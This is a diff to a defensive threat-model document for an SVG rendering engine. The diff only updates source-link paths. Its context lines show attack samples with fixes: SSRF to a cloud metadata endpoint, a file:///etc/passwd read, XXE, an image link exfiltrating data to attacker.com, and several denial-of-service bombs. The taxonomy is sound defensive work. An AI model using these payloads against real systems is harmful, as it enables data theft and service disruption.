@@ -22,7 +22,7 @@ Each case has a number (`section.case`, e.g. `3.1`) and four parts:
       *suggested starting limits*, not current behavior).
 
 The engine is **not a security boundary** (see the main
-[README §4](README.md)); this document is a taxonomy of *what exists*, not a
+[architecture §4](../architecture.md)); this document is a taxonomy of *what exists*, not a
 claim that the engine defends against it.
 
 ## Priority overview
@@ -154,7 +154,7 @@ of whatever is running the engine.
 ```
 
 - **Fix:**
-  - **Where (Stage 4 — Build):** path parser `layout::svg::primitives::geometry::parse_path` ([geometry.rs:198](components/layout/svg/primitives/geometry.rs#L198)).
+  - **Where (Stage 4 — Build):** path parser `layout::svg::primitives::geometry::parse_path` ([geometry.rs:198](../../../layout/svg/primitives/geometry.rs#L198)).
   - **Describe the fix:** fuzz the path parser with malformed `d` strings (cargo-fuzz / OSS-Fuzz) and audit any `unsafe` there; treat a panic as a bug to fix, not a crash to swallow.
 
 **1.2 — Malformed shape geometry** *(tessellator + rasterizer)*
@@ -171,7 +171,7 @@ tessellator/rasterizer.
 ```
 
 - **Fix:**
-  - **Where (Stage 5 — Render):** tessellator `servo_svg::tessellator` ([tessellator.rs](components/svg/src/tessellator.rs)) via `lyon`; rasterizer `servo_svg::renderer` ([renderer/](components/svg/src/renderer/)) via `vello_cpu`.
+  - **Where (Stage 5 — Render):** tessellator `servo_svg::tessellator` ([tessellator.rs](../../render/tessellator.rs)) via `lyon`; rasterizer `servo_svg::renderer` ([renderer/](../../render/renderer/)) via `vello_cpu`.
   - **Describe the fix:** fuzz the tessellator and rasterizer with degenerate geometry and audit their `unsafe` blocks.
 
 **1.3 — Crafted `<text>` → font shaping** *(FFI — HarfBuzz)*
@@ -203,7 +203,7 @@ memory-safety bug in the image decoder.
 ```
 
 - **Fix:**
-  - **Where (Stage 3 — Fetch):** `net::image_cache` ([image_cache.rs](components/net/image_cache.rs)) — `resvg`/`tiny-skia` decode.
+  - **Where (Stage 3 — Fetch):** `net::image_cache` ([image_cache.rs](../../../net/image_cache.rs)) — `resvg`/`tiny-skia` decode.
   - **Describe the fix:** fuzz image decode and audit the FFI/`unsafe` boundary.
 
 ## 2. Cross-Site Scripting (XSS) — active content
@@ -318,7 +318,7 @@ theft), internal services, and port scanning of the private network.
 <svg><image href="http://169.254.169.254/latest/meta-data/" width="100" height="100"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 3 — Fetch, earliest):** `net::http_loader` scheme dispatch ([http_loader.rs:281](components/net/http_loader.rs#L281), non-`http(s)` guard at [http_loader.rs:1193](components/net/http_loader.rs#L1193)) — add the URL allowlist here so blocked schemes never reach the network; SVG initiates the fetch at `layout::svg::builder::build_image_tag` ([builder.rs:699](components/layout/svg/builder.rs#L699)).
+  - **Where (Stage 3 — Fetch, earliest):** `net::http_loader` scheme dispatch ([http_loader.rs:281](../../../net/http_loader.rs#L281), non-`http(s)` guard at [http_loader.rs:1193](../../../net/http_loader.rs#L1193)) — add the URL allowlist here so blocked schemes never reach the network; SVG initiates the fetch at `layout::svg::builder::build_image_tag` ([builder.rs:699](../../../layout/svg/builder/mod.rs#L699)).
   - **Describe the fix:** add a URL allowlist at image resolution — allow only same-origin / `data:` / `blob:`; reject `http(s)://` and `file://` unless the caller explicitly opts in.
 
 **3.2 — External stylesheet / `@import`**
@@ -370,7 +370,7 @@ document and, from there, to the attacker.
 <svg><text>&xxe;</text></svg>
 ```
 - **Fix:**
-  - **Where (Stage 1 — Parse, earliest):** XML parser — `xml5ever` via `script::dom::servoparser::xml::Tokenizer` ([xml.rs:42](components/script/dom/servoparser/xml.rs#L42)) — disable external DTD/entity resolution at tokenizer/tree-builder construction.
+  - **Where (Stage 1 — Parse, earliest):** XML parser — `xml5ever` via `script::dom::servoparser::xml::Tokenizer` ([xml.rs:42](../../../script/dom/servoparser/xml.rs#L42)) — disable external DTD/entity resolution at tokenizer/tree-builder construction.
   - **Describe the fix:** disable external-entity/DTD resolution in the XML parser — verify Servo's parser neither loads external DTDs nor expands external entities.
 
 **4.2 — Local file inclusion via `file://` URL**
@@ -384,7 +384,7 @@ document and, from there, to the attacker.
 <svg><image href="file:///etc/passwd" width="100" height="100"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 3 — Fetch, earliest):** `net::http_loader` ([http_loader.rs:281](components/net/http_loader.rs#L281)) — reject `file://`/local schemes at the fetch layer (`is_local_scheme`); SVG resolution point is `layout::svg::builder::build_image_tag` ([builder.rs:699](components/layout/svg/builder.rs#L699)).
+  - **Where (Stage 3 — Fetch, earliest):** `net::http_loader` ([http_loader.rs:281](../../../net/http_loader.rs#L281)) — reject `file://`/local schemes at the fetch layer (`is_local_scheme`); SVG resolution point is `layout::svg::builder::build_image_tag` ([builder.rs:699](../../../layout/svg/builder/mod.rs#L699)).
   - **Describe the fix:** reject the `file://` scheme in image/CSS URL resolution (same allowlist as SSRF).
 
 ## 5. Data Exfiltration
@@ -424,7 +424,7 @@ directly to the attacker's server.
 <svg><image href="https://attacker.com/collect?d=SECRET" width="1" height="1"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 3 — Fetch, earliest):** `net::http_loader` ([http_loader.rs:281](components/net/http_loader.rs#L281)) — same scheme/URL allowlist as SSRF; SVG fetch initiated at `layout::svg::builder::build_image_tag` ([builder.rs:699](components/layout/svg/builder.rs#L699)).
+  - **Where (Stage 3 — Fetch, earliest):** `net::http_loader` ([http_loader.rs:281](../../../net/http_loader.rs#L281)) — same scheme/URL allowlist as SSRF; SVG fetch initiated at `layout::svg::builder::build_image_tag` ([builder.rs:699](../../../layout/svg/builder/mod.rs#L699)).
   - **Describe the fix:** same URL allowlist — block external URLs, or don't resolve external references at all.
 
 ## 6. Denial of Service (DoS) — resource exhaustion
@@ -448,7 +448,7 @@ below are **suggested starting limits** — none are implemented yet.
 <svg><g><g><g> <!-- …100,000 nested <g>… --> </g></g></g></svg>
 ```
 - **Fix:**
-  - **Where (Stage 1 — Parse, earliest):** `script::dom::servoparser::Sink` — `create_element` ([mod.rs:1831](components/script/dom/servoparser/mod.rs#L1831)) / `create_element_for_token` (:2129): cap tree depth during DOM construction. Defense-in-depth at render: `servo_svg::traversal::render_svg_tree` / `render_node` ([traversal.rs:36](components/svg/src/traversal.rs#L36)).
+  - **Where (Stage 1 — Parse, earliest):** `script::dom::servoparser::Sink` — `create_element` ([mod.rs:1831](../../../script/dom/servoparser/mod.rs#L1831)) / `create_element_for_token` (:2129): cap tree depth during DOM construction. Defense-in-depth at render: `servo_svg::traversal::render_svg_tree` / `render_node` ([traversal.rs:36](../../render/traversal.rs#L36)).
   - **Describe the fix:** cap element nesting depth (e.g. max 512).
 
 **6.2 — Deep acyclic `<use>` chain**
@@ -468,7 +468,7 @@ below are **suggested starting limits** — none are implemented yet.
 </svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](components/layout/svg/builder.rs#L525)).
+  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](../../../layout/svg/builder/mod.rs#L525)).
   - **Describe the fix:** cap `<use>` resolution depth (e.g. max 256), alongside the existing cycle set.
 
 ### `<use>` cycles
@@ -484,7 +484,7 @@ below are **suggested starting limits** — none are implemented yet.
 <svg><g id="a"><use href="#a"/></g></svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](components/layout/svg/builder.rs#L525)) — the existing `resolving` path-set.
+  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](../../../layout/svg/builder/mod.rs#L525)) — the existing `resolving` path-set.
   - **Describe the fix:** already in place — the `resolving` path-set stops the cycle; keep it.
 
 **6.4 — Indirect cycle** — `covered` (cycle detection)
@@ -498,7 +498,7 @@ below are **suggested starting limits** — none are implemented yet.
 <svg><g id="l1"><use href="#l2"/></g><g id="l2"><use href="#l1"/></g></svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](components/layout/svg/builder.rs#L525)) — the existing `resolving` path-set.
+  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](../../../layout/svg/builder/mod.rs#L525)) — the existing `resolving` path-set.
   - **Describe the fix:** already in place; keep.
 
 ### `<use>` amplification
@@ -519,7 +519,7 @@ below are **suggested starting limits** — none are implemented yet.
 </svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](components/layout/svg/builder.rs#L525)).
+  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](../../../layout/svg/builder/mod.rs#L525)).
   - **Describe the fix:** cap the total expanded node count after `<use>` resolution (e.g. max 100,000).
 
 **6.6 — Quadratic blow-up**
@@ -538,7 +538,7 @@ below are **suggested starting limits** — none are implemented yet.
 </svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](components/layout/svg/builder.rs#L525)).
+  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](../../../layout/svg/builder/mod.rs#L525)).
   - **Describe the fix:** same total expanded-node cap.
 
 **6.7 — Command amplification (big-but-legit subtree)**
@@ -555,7 +555,7 @@ below are **suggested starting limits** — none are implemented yet.
 </svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](components/layout/svg/builder.rs#L525)).
+  - **Where (Stage 4 — Build):** `layout::svg::builder::resolve_use_children` ([builder.rs:525](../../../layout/svg/builder/mod.rs#L525)).
   - **Describe the fix:** cap the number of `<use>` instances (e.g. max 10,000) in addition to the node-count cap.
 
 ### Geometry & rendering bombs
@@ -571,7 +571,7 @@ below are **suggested starting limits** — none are implemented yet.
 <svg width="100000" height="100000"><rect width="100000" height="100000"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::build_svg_tree` ([mod.rs:41](components/layout/svg/mod.rs#L41)) — viewport/viewBox setup.
+  - **Where (Stage 4 — Build):** `layout::svg::build_svg_tree` ([mod.rs:41](../../../layout/svg/mod.rs#L41)) — viewport/viewBox setup.
   - **Describe the fix:** keep the `u16` side cap, and add a pixel-area cap (e.g. max 2²⁸ ≈ 268 M px); reject larger viewports up front.
 
 **6.9 — Unclamped blur `stdDeviation`**
@@ -586,7 +586,7 @@ below are **suggested starting limits** — none are implemented yet.
 <rect width="100" height="100" filter="url(#b)"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::defines::FilterParser` ([defines.rs:332](components/layout/svg/defines.rs#L332)) — `feGaussianBlur` branch at :400-401.
+  - **Where (Stage 4 — Build):** `layout::svg::defines::FilterParser` ([defines.rs:332](../../../layout/svg/defines/mod.rs#L332)) — `feGaussianBlur` branch at :400-401.
   - **Describe the fix:** clamp `feGaussianBlur` `stdDeviation` (e.g. [0, 1000], or ≤ the filter region size).
 
 **6.10 — Huge path segment count → tessellation blowup**
@@ -600,7 +600,7 @@ below are **suggested starting limits** — none are implemented yet.
 <svg><path d="M0,0 L1,1 L2,2 L3,3 <!-- …1,000,000 segments… -->"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::primitives::geometry::parse_path` ([geometry.rs:198](components/layout/svg/primitives/geometry.rs#L198)).
+  - **Where (Stage 4 — Build):** `layout::svg::primitives::geometry::parse_path` ([geometry.rs:198](../../../layout/svg/primitives/geometry.rs#L198)).
   - **Describe the fix:** cap the `d` command/segment count (e.g. max 100,000).
 
 **6.11 — Excessive element count**
@@ -614,7 +614,7 @@ below are **suggested starting limits** — none are implemented yet.
 <svg> <!-- 500,000 × <rect/> --> </svg>
 ```
 - **Fix:**
-  - **Where (Stage 1 — Parse, earliest):** `script::dom::servoparser::Sink` — `create_element` ([mod.rs:1831](components/script/dom/servoparser/mod.rs#L1831)) / `parse_complete_string_chunk` (:679): cap total element count during DOM construction.
+  - **Where (Stage 1 — Parse, earliest):** `script::dom::servoparser::Sink` — `create_element` ([mod.rs:1831](../../../script/dom/servoparser/mod.rs#L1831)) / `parse_complete_string_chunk` (:679): cap total element count during DOM construction.
   - **Describe the fix:** cap total element count (e.g. max 100,000).
 
 **6.12 — Recursive paint server (pattern)**
@@ -629,7 +629,7 @@ below are **suggested starting limits** — none are implemented yet.
 <rect width="100" height="100" fill="url(#p)"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 5 — Render):** `servo_svg::visitor::PaintServerFixupVisitor` ([visitor.rs:23](components/svg/src/visitor.rs#L23)) and `servo_svg::renderer::pattern` ([pattern.rs](components/svg/src/renderer/pattern.rs)).
+  - **Where (Stage 5 — Render):** `servo_svg::visitor::PaintServerFixupVisitor` (historical `visitor.rs`; now handled in the model/render traversal) and `servo_svg::renderer::pattern` ([pattern.rs](../../render/renderer/pattern.rs)).
   - **Describe the fix:** cap paint-server reference depth (e.g. max 16 nested `url(#…)` resolutions).
 
 **6.13 — Extreme stroke / dash values**
@@ -643,7 +643,7 @@ below are **suggested starting limits** — none are implemented yet.
 <svg><path d="M0,0 L1000,1000" stroke="black" stroke-width="1000000" stroke-dasharray="1 1000000"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 4 — Build):** `layout::svg::style::apply_stroke_presentation_attrs` ([style.rs:344](components/layout/svg/style.rs#L344)) — `stroke-width` :393, `stroke-dasharray` :422.
+  - **Where (Stage 4 — Build):** `layout::svg::style::apply_stroke_presentation_attrs` ([style.rs:344](../../../layout/svg/style/mod.rs#L344)) — `stroke-width` :393, `stroke-dasharray` :422.
   - **Describe the fix:** clamp `stroke-width` (e.g. ≤ 10,000) and bound `stroke-dasharray` length/value range.
 
 ### Parser-level DoS
@@ -665,7 +665,7 @@ below are **suggested starting limits** — none are implemented yet.
 <svg>&c;</svg>
 ```
 - **Fix:**
-  - **Where (Stage 1 — Parse, earliest):** XML parser — `xml5ever` via `script::dom::servoparser::xml::Tokenizer` ([xml.rs:42](components/script/dom/servoparser/xml.rs#L42)) — enforce entity-expansion limits at tokenizer/tree-builder construction.
+  - **Where (Stage 1 — Parse, earliest):** XML parser — `xml5ever` via `script::dom::servoparser::xml::Tokenizer` ([xml.rs:42](../../../script/dom/servoparser/xml.rs#L42)) — enforce entity-expansion limits at tokenizer/tree-builder construction.
   - **Describe the fix:** parser-level entity-expansion limits (libxml2-style caps) — verify Servo's XML parser applies them.
 
 **6.15 — Decompression bomb (SVGZ / gzip)** *(CWE-409)*
@@ -728,7 +728,7 @@ execution / data tampering in the host.
 <svg width="1" height="1"><image href="https://tracker.example/pixel.svg"/></svg>
 ```
 - **Fix:**
-  - **Where (Stage 3 — Fetch, earliest):** `net::http_loader` ([http_loader.rs:281](components/net/http_loader.rs#L281)) — same URL allowlist as SSRF; SVG fetch initiated at `layout::svg::builder::build_image_tag` ([builder.rs:699](components/layout/svg/builder.rs#L699)).
+  - **Where (Stage 3 — Fetch, earliest):** `net::http_loader` ([http_loader.rs:281](../../../net/http_loader.rs#L281)) — same URL allowlist as SSRF; SVG fetch initiated at `layout::svg::builder::build_image_tag` ([builder.rs:699](../../../layout/svg/builder/mod.rs#L699)).
   - **Describe the fix:** block external fetches by default (the same URL allowlist), so no third-party request can be triggered.
 
 ---
